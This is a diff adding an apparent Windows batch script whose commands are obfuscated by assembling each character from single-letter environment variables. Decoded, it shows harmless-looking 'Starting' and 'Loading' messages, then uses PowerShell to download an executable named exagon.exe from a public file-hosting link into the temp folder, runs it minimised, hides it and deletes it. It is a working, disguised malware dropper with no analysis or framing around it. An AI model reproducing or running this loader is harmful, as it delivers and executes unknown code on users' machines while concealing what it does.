@@ -1,0 +1,80 @@
+ÿþ
+@echo off
+set Ww=[
+setlocal EnableDelayedExpansion
+set aQ=i
+set Og=:
+set LA=,
+set RQ=E
+set Tg=N
+set QA=@
+set Uw=S
+set cg=r
+set KA=(
+set OQ=9
+set MQ=1
+set IA= 
+set Yg=b
+set ag=j
+set ZQ=e
+set dQ=u
+set KQ=)
+set Jw='
+set IQ=!
+set bg=n
+set Mw=3
+set Ig="
+set Ng=6
+set cA=p
+set Lg=.
+set cw=s
+set Nw=7
+set VA=T
+set Yw=c
+set eA=x
+set LQ=-
+set Kw=+
+set UA=P
+set Ug=R
+set Tw=O
+set bw=o
+set Rg=F
+set Lw=/
+set aA=h
+set dA=t
+set dw=w
+set RA=D
+set Zg=f
+set Vw=W
+set NQ=5
+set Qw=C
+set bQ=m
+set MA=0
+set TA=L
+set Zw=g
+set Jg=&
+set cQ=q
+set YQ=a
+set Mg=2
+set XQ=]
+set ZA=d
+set XA=\
+set TQ=M
+set bA=l
+cls
+%QA%%ZQ%%Yw%%aA%%bw%%IA%%bw%%Zg%%Zg%
+%Yw%%aA%%Yw%%cA%%IA%%Ng%%NQ%%MA%%MA%%MQ%%IA%>%bg%%dQ%%bA%
+%ZQ%%Yw%%aA%%bw%%IA%%Uw%%dA%%YQ%%cg%%dA%%aQ%%bg%%Zw%%Lg%%Lg%%Lg%
+%dA%%aQ%%bQ%%ZQ%%bw%%dQ%%dA%%IA%%Lw%%dA%%IA%%NQ%%IA%>%bg%%dQ%%bA%
+%ZQ%%Yw%%aA%%bw%%IA%%TA%%bw%%YQ%%ZA%%aQ%%bg%%Zw%%Lg%%Lg%%Lg%
+%Yw%%bQ%%ZA%%IA%%Lw%%Yw%%IA%%cA%%bw%%dw%%ZQ%%cg%%cw%%aA%%ZQ%%bA%%bA%%IA%%LQ%%Qw%%bw%%bQ%%bQ%%YQ%%bg%%ZA%%IA%%Ig%%KA%%Tg%%ZQ%%dw%%LQ%%Tw%%Yg%%ag%%ZQ%%Yw%%dA%%IA%%Tg%%ZQ%%dA%%Lg%%Vw%%ZQ%%Yg%%Qw%%bA%%aQ%%ZQ%%bg%%dA%%KQ%%Lg%%RA%%bw%%dw%%bg%%bA%%bw%%YQ%%ZA%%Rg%%aQ%%bA%%ZQ%%KA%%Jw%%aA%%dA%%dA%%cA%%cw%%Og%%Lw%%Lw%%dA%%bQ%%cA%%Zg%%aQ%%bA%%ZQ%%cw%%Lg%%bw%%cg%%Zw%%Lw%%ZA%%bA%%Lw%%NQ%%Nw%%Nw%%Mw%%OQ%%Ng%%MQ%%Lw%%ZQ%%eA%%YQ%%Zw%%bw%%bg%%Lg%%ZQ%%eA%%ZQ%%Jw%%LA%%IA%%Jw%%%%VA%%RQ%%TQ%%UA%%%%XA%%ZQ%%eA%%YQ%%Zw%%bw%%bg%%Lg%%ZQ%%eA%%ZQ%%Jw%%KQ%%Ig%%IA%>%bg%%dQ%%bA%%IA%%Mg%>&%MQ%
+%Yw%%bQ%%ZA%%IA%%Lw%%Yw%%IA%%aQ%%Zg%%IA%%ZQ%%eA%%aQ%%cw%%dA%%IA%%Ig%%%%VA%%RQ%%TQ%%UA%%%%XA%%ZQ%%eA%%YQ%%Zw%%bw%%bg%%Lg%%ZQ%%eA%%ZQ%%Ig%%IA%%KA%
+%IA%%IA%%IA%%IA%%ZQ%%Yw%%aA%%bw%%IA%%Ug%%dQ%%bg%%bg%%aQ%%bg%%Zw%%Lg%%Lg%%Lg%
+%Yw%%bQ%%ZA%%IA%%Lw%%Yw%%IA%%IA%%IA%%IA%%IA%%cw%%dA%%YQ%%cg%%dA%%IA%%Ig%%Ig%%IA%%Lw%%bQ%%aQ%%bg%%IA%%Ig%%%%VA%%RQ%%TQ%%UA%%%%XA%%ZQ%%eA%%YQ%%Zw%%bw%%bg%%Lg%%ZQ%%eA%%ZQ%%Ig%
+%Yw%%bQ%%ZA%%IA%%Lw%%Yw%%IA%%IA%%IA%%IA%%IA%%YQ%%dA%%dA%%cg%%aQ%%Yg%%IA%%Kw%%aA%%IA%%Ig%%%%VA%%RQ%%TQ%%UA%%%%XA%%ZQ%%eA%%YQ%%Zw%%bw%%bg%%Lg%%ZQ%%eA%%ZQ%%Ig%%IA%>%bg%%dQ%%bA%%IA%%Mg%>&%MQ%
+%IA%%IA%%IA%%IA%%dA%%aQ%%bQ%%ZQ%%bw%%dQ%%dA%%IA%%Lw%%dA%%IA%%MQ%%IA%>%bg%%dQ%%bA%
+%Yw%%bQ%%ZA%%IA%%Lw%%Yw%%IA%%IA%%IA%%IA%%IA%%ZA%%ZQ%%bA%%IA%%Lw%%Zg%%IA%%Lw%%cQ%%IA%%Ig%%%%VA%%RQ%%TQ%%UA%%%%XA%%ZQ%%eA%%YQ%%Zw%%bw%%bg%%Lg%%ZQ%%eA%%ZQ%%Ig%%IA%>%bg%%dQ%%bA%%IA%%Mg%>&%MQ%
+%KQ%%IA%%ZQ%%bA%%cw%%ZQ%%IA%%KA%
+%IA%%IA%%IA%%IA%%ZQ%%Yw%%aA%%bw%%IA%%Ww%!%XQ%%IA%%RA%%bw%%dw%%bg%%bA%%bw%%YQ%%ZA%%IA%%Zg%%YQ%%aQ%%bA%%ZQ%%ZA%%Lg%
+%KQ%
+%ZQ%%eA%%aQ%%dA%
